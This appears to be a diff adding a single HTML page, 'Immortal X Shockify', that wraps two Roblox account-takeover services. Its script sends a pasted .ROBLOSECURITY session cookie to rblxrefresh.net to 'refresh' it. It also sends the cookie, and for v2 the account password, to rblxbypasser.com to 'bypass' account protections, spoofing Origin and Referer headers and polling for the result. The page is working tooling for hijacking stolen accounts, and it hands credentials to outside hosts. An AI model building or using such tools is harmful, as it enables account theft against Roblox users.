@@ -1,0 +1,574 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Immortal X Shockify</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Space+Grotesk:wght@400;500;700&display=swap');
+
+    *, *::before, *::after {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    :root {
+      --bg: #0a0a0a;
+      --fg: #f5f5f5;
+      --card: #111111;
+      --muted: #a3a3a3;
+      --border: #222222;
+      --primary: #ffffff;
+      --primary-fg: #0a0a0a;
+    }
+
+    html, body {
+      background: var(--bg);
+      color: var(--fg);
+      font-family: 'Space Grotesk', system-ui, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      min-height: 100vh;
+    }
+
+    .noise {
+      position: fixed;
+      inset: 0;
+      pointer-events: none;
+      opacity: 0.5;
+      background-image:
+        radial-gradient(rgba(255,255,255,0.04) 1px, transparent 1px),
+        radial-gradient(rgba(255,255,255,0.02) 1px, transparent 1px);
+      background-size: 24px 24px, 12px 12px;
+      background-position: 0 0, 6px 6px;
+      z-index: 0;
+    }
+
+    .container {
+      position: relative;
+      z-index: 1;
+      max-width: 1000px;
+      margin: 0 auto;
+      padding: 0 24px;
+    }
+
+    header {
+      border-bottom: 1px solid var(--border);
+      padding: 32px 0;
+    }
+
+    .header-inner {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 16px;
+    }
+
+    h1 {
+      font-size: 1.75rem;
+      font-weight: 700;
+      letter-spacing: -0.02em;
+      text-shadow: 2px 0 rgba(255,255,255,0.04), -2px 0 rgba(255,255,255,0.04);
+    }
+
+    .badge {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.65rem;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 0.1em;
+    }
+
+    nav {
+      display: flex;
+      gap: 8px;
+      margin-top: 16px;
+    }
+
+    .tab-btn {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.7rem;
+      text-transform: uppercase;
+      letter-spacing: 0.12em;
+      padding: 10px 18px;
+      border: 1px solid var(--border);
+      background: transparent;
+      color: var(--muted);
+      cursor: pointer;
+      transition: all 0.15s ease;
+    }
+
+    .tab-btn:hover {
+      color: var(--fg);
+      border-color: var(--fg);
+    }
+
+    .tab-btn.active {
+      background: var(--primary);
+      color: var(--primary-fg);
+      border-color: var(--primary);
+    }
+
+    main {
+      padding: 48px 0;
+    }
+
+    .panel {
+      border: 1px solid var(--border);
+      background: var(--card);
+      padding: 40px;
+      box-shadow: 0 0 60px rgba(255,255,255,0.03);
+    }
+
+    .panel-subtitle {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.65rem;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 0.12em;
+      margin-bottom: 8px;
+    }
+
+    .panel-title {
+      font-size: 2.25rem;
+      font-weight: 700;
+      letter-spacing: -0.02em;
+      margin-bottom: 32px;
+    }
+
+    label {
+      display: block;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.65rem;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 0.1em;
+      margin-bottom: 8px;
+    }
+
+    textarea, input[type="password"] {
+      width: 100%;
+      background: var(--bg);
+      border: 1px solid var(--border);
+      padding: 16px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.8rem;
+      color: var(--fg);
+      outline: none;
+      transition: border-color 0.15s ease;
+      resize: none;
+    }
+
+    textarea:focus, input[type="password"]:focus {
+      border-color: var(--fg);
+    }
+
+    textarea::placeholder, input::placeholder {
+      color: #555;
+    }
+
+    .version-row {
+      display: flex;
+      gap: 8px;
+      margin-bottom: 24px;
+    }
+
+    .version-btn {
+      flex: 1;
+      padding: 14px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.7rem;
+      text-transform: uppercase;
+      letter-spacing: 0.12em;
+      border: 1px solid var(--border);
+      background: transparent;
+      color: var(--muted);
+      cursor: pointer;
+      transition: all 0.15s ease;
+    }
+
+    .version-btn:hover {
+      color: var(--fg);
+      border-color: var(--fg);
+    }
+
+    .version-btn.active {
+      background: var(--primary);
+      color: var(--primary-fg);
+      border-color: var(--primary);
+    }
+
+    .action-btn {
+      margin-top: 16px;
+      padding: 14px 36px;
+      background: var(--primary);
+      color: var(--primary-fg);
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.75rem;
+      text-transform: uppercase;
+      letter-spacing: 0.12em;
+      border: none;
+      cursor: pointer;
+      transition: opacity 0.15s ease;
+    }
+
+    .action-btn:hover {
+      opacity: 0.85;
+    }
+
+    .action-btn:disabled {
+      opacity: 0.3;
+      cursor: not-allowed;
+    }
+
+    .result-block {
+      margin-top: 24px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      display: none;
+    }
+
+    .result-block.visible {
+      display: block;
+    }
+
+    .result-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 12px 16px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .result-label {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.65rem;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 0.1em;
+    }
+
+    .copy-btn {
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.65rem;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 0.1em;
+      background: none;
+      border: none;
+      cursor: pointer;
+      transition: color 0.15s ease;
+    }
+
+    .copy-btn:hover {
+      color: var(--fg);
+    }
+
+    .copy-btn.copied {
+      color: #4ade80;
+    }
+
+    pre {
+      padding: 16px;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.7rem;
+      line-height: 1.6;
+      color: var(--fg);
+      white-space: pre-wrap;
+      word-break: break-all;
+      max-height: 400px;
+      overflow: auto;
+    }
+
+    footer {
+      border-top: 1px solid var(--border);
+      padding: 24px 0;
+    }
+
+    .footer-inner {
+      display: flex;
+      justify-content: space-between;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.65rem;
+      color: var(--muted);
+    }
+
+    .hidden { display: none !important; }
+
+    .cors-warning {
+      margin-top: 16px;
+      padding: 12px 16px;
+      border: 1px solid #444;
+      background: #151515;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.7rem;
+      color: var(--muted);
+      line-height: 1.5;
+      display: none;
+    }
+
+    .cors-warning.visible { display: block; }
+  </style>
+</head>
+<body>
+  <div class="noise"></div>
+
+  <header>
+    <div class="container header-inner">
+      <h1>IMMORTAL <span style="color:var(--muted)">×</span> SHOCKIFY</h1>
+      <span class="badge">monochrome / utility</span>
+    </div>
+    <div class="container">
+      <nav>
+        <button class="tab-btn active" onclick="setTab('refresher')">01 — Refresher</button>
+        <button class="tab-btn" onclick="setTab('bypasser')">02 — Bypasser</button>
+      </nav>
+    </div>
+  </header>
+
+  <main class="container">
+    <!-- Refresher Panel -->
+    <div id="panel-refresher" class="panel">
+      <div class="panel-subtitle">rblxrefresh.net · v2 · no session kick</div>
+      <h2 class="panel-title">Refresher</h2>
+
+      <label>.ROBLOSECURITY cookie</label>
+      <textarea id="refresh-cookie" rows="5" placeholder="_|WARNING:-DO-NOT-SHARE-THIS..."></textarea>
+
+      <button class="action-btn" id="refresh-btn" onclick="doRefresh()">Refresh V2</button>
+
+      <div class="cors-warning" id="refresh-cors">
+        ⚠ CORS blocked the request. Browser security prevents direct calls to this API.<br>
+        Use the hosted app at <a href="https://immoxshockify.lovable.app" style="color:var(--fg)">immoxshockify.lovable.app</a> or run through a proxy.
+      </div>
+
+      <div class="result-block" id="refresh-result">
+        <div class="result-header">
+          <span class="result-label">Result</span>
+          <button class="copy-btn" onclick="copyResult('refresh-result-text', this)">Copy</button>
+        </div>
+        <pre id="refresh-result-text"></pre>
+      </div>
+    </div>
+
+    <!-- Bypasser Panel -->
+    <div id="panel-bypasser" class="panel hidden">
+      <div class="panel-subtitle">rblxbypasser.com · v1 / v2</div>
+      <h2 class="panel-title">Account Bypasser</h2>
+
+      <div class="version-row">
+        <button class="version-btn active" onclick="setBypassVer('v1')">v1</button>
+        <button class="version-btn" onclick="setBypassVer('v2')">v2</button>
+      </div>
+
+      <label>.ROBLOSECURITY cookie</label>
+      <textarea id="bypass-cookie" rows="5" placeholder="_|WARNING:-DO-NOT-SHARE-THIS..."></textarea>
+
+      <div id="bypass-password-wrap" class="hidden" style="margin-top:16px;">
+        <label>Password</label>
+        <input type="password" id="bypass-password" placeholder="account password" />
+      </div>
+
+      <button class="action-btn" id="bypass-btn" onclick="doBypass()">Initiate Bypass V1</button>
+
+      <div class="cors-warning" id="bypass-cors">
+        ⚠ CORS blocked the request. Browser security prevents direct calls to this API.<br>
+        Use the hosted app at <a href="https://immoxshockify.lovable.app" style="color:var(--fg)">immoxshockify.lovable.app</a> or run through a proxy.
+      </div>
+
+      <div class="result-block" id="bypass-result">
+        <div class="result-header">
+          <span class="result-label">Result</span>
+          <button class="copy-btn" onclick="copyResult('bypass-result-text', this)">Copy</button>
+        </div>
+        <pre id="bypass-result-text"></pre>
+      </div>
+    </div>
+  </main>
+
+  <footer>
+    <div class="container footer-inner">
+      <span>© Immortal X Shockify</span>
+      <span>v1.0</span>
+    </div>
+  </footer>
+
+  <script>
+    let currentTab = 'refresher';
+    let bypassVer = 'v1';
+
+    function setTab(tab) {
+      currentTab = tab;
+      document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+      event.target.classList.add('active');
+
+      document.getElementById('panel-refresher').classList.toggle('hidden', tab !== 'refresher');
+      document.getElementById('panel-bypasser').classList.toggle('hidden', tab !== 'bypasser');
+    }
+
+    function setBypassVer(v) {
+      bypassVer = v;
+      document.querySelectorAll('.version-btn').forEach(b => b.classList.remove('active'));
+      event.target.classList.add('active');
+
+      const pwWrap = document.getElementById('bypass-password-wrap');
+      pwWrap.classList.toggle('hidden', v !== 'v2');
+
+      const btn = document.getElementById('bypass-btn');
+      btn.textContent = 'Initiate Bypass ' + v.toUpperCase();
+    }
+
+    async function doRefresh() {
+      const cookie = document.getElementById('refresh-cookie').value.trim();
+      if (!cookie) return;
+
+      const btn = document.getElementById('refresh-btn');
+      const resultBlock = document.getElementById('refresh-result');
+      const resultText = document.getElementById('refresh-result-text');
+      const corsWarn = document.getElementById('refresh-cors');
+
+      btn.disabled = true;
+      btn.textContent = 'Refreshing…';
+      resultBlock.classList.remove('visible');
+      corsWarn.classList.remove('visible');
+
+      try {
+        const res = await fetch('https://www.rblxrefresh.net/refreshv2', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+          body: 'cookie=' + encodeURIComponent(cookie),
+        });
+        const text = await res.text();
+        resultText.textContent = 'Status: ' + res.status + '\n\n' + text;
+        resultBlock.classList.add('visible');
+      } catch (err) {
+        if (err.name === 'TypeError' && err.message.includes('fetch')) {
+          corsWarn.classList.add('visible');
+        }
+        resultText.textContent = 'Error: ' + err.message;
+        resultBlock.classList.add('visible');
+      } finally {
+        btn.disabled = false;
+        btn.textContent = 'Refresh V2';
+      }
+    }
+
+    async function doBypass() {
+      const cookie = document.getElementById('bypass-cookie').value.trim();
+      if (!cookie) return;
+
+      const btn = document.getElementById('bypass-btn');
+      const resultBlock = document.getElementById('bypass-result');
+      const resultText = document.getElementById('bypass-result-text');
+      const corsWarn = document.getElementById('bypass-cors');
+
+      btn.disabled = true;
+      btn.textContent = 'Bypassing…';
+      resultBlock.classList.remove('visible');
+      corsWarn.classList.remove('visible');
+
+      try {
+        const password = bypassVer === 'v2' ? document.getElementById('bypass-password').value : null;
+        const payload = {
+          cookie: cookie,
+          directoryPath: '',
+          version: bypassVer,
+          password: bypassVer === 'v2' ? password : null,
+        };
+
+        const res = await fetch('https://rblxbypasser.com/api/bypass', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'Accept': 'application/json',
+            'Origin': 'https://rblxbypasser.com',
+            'Referer': 'https://rblxbypasser.com/',
+          },
+          body: JSON.stringify(payload),
+        });
+
+        let json;
+        const text = await res.text();
+        try { json = JSON.parse(text); } catch { json = null; }
+
+        if (!json || !json.success || !json.data?.token) {
+          resultText.textContent = 'Status: ' + res.status + '\n\n' + (json ? JSON.stringify(json, null, 2) : text);
+          resultBlock.classList.add('visible');
+          btn.disabled = false;
+          btn.textContent = 'Initiate Bypass ' + bypassVer.toUpperCase();
+          return;
+        }
+
+        // Poll for progress
+        const token = json.data.token;
+        const started = Date.now();
+        const timeoutMs = 90000;
+        let lastPayload = null;
+
+        while (Date.now() - started < timeoutMs) {
+          await new Promise(r => setTimeout(r, 2000));
+
+          try {
+            const pr = await fetch('https://rblxbypasser.com/api/progress?token=' + encodeURIComponent(token), {
+              headers: {
+                'Accept': 'application/json',
+                'Origin': 'https://rblxbypasser.com',
+                'Referer': 'https://rblxbypasser.com/',
+              },
+            });
+            const ptext = await pr.text();
+            let pjson;
+            try { pjson = JSON.parse(ptext); } catch { continue; }
+            lastPayload = pjson;
+
+            const progress = pjson.progress !== undefined ? pjson.progress : pjson.Progress;
+            const error = pjson.error || pjson.Error;
+
+            if (error) {
+              resultText.textContent = JSON.stringify(pjson, null, 2);
+              resultBlock.classList.add('visible');
+              btn.disabled = false;
+              btn.textContent = 'Initiate Bypass ' + bypassVer.toUpperCase();
+              return;
+            }
+            if (Number(progress) >= 100) {
+              resultText.textContent = JSON.stringify(pjson, null, 2);
+              resultBlock.classList.add('visible');
+              btn.disabled = false;
+              btn.textContent = 'Initiate Bypass ' + bypassVer.toUpperCase();
+              return;
+            }
+          } catch {
+            // keep polling
+          }
+        }
+
+        resultText.textContent = 'Timed out waiting for bypass to finish.\n\nLast progress payload:\n' + JSON.stringify(lastPayload, null, 2);
+        resultBlock.classList.add('visible');
+      } catch (err) {
+        if (err.name === 'TypeError' && err.message.includes('fetch')) {
+          corsWarn.classList.add('visible');
+        }
+        resultText.textContent = 'Error: ' + err.message;
+        resultBlock.classList.add('visible');
+      } finally {
+        btn.disabled = false;
+        btn.textContent = 'Initiate Bypass ' + bypassVer.toUpperCase();
+      }
+    }
+
+    function copyResult(id, btn) {
+      const text = document.getElementById(id).textContent;
+      navigator.clipboard.writeText(text).then(() => {
+        btn.textContent = 'Copied!';
+        btn.classList.add('copied');
+        setTimeout(() => {
+          btn.textContent = 'Copy';
+          btn.classList.remove('copied');
+        }, 1500);
+      }).catch(() => {});
+    }
+  </script>
+</body>
+</html>
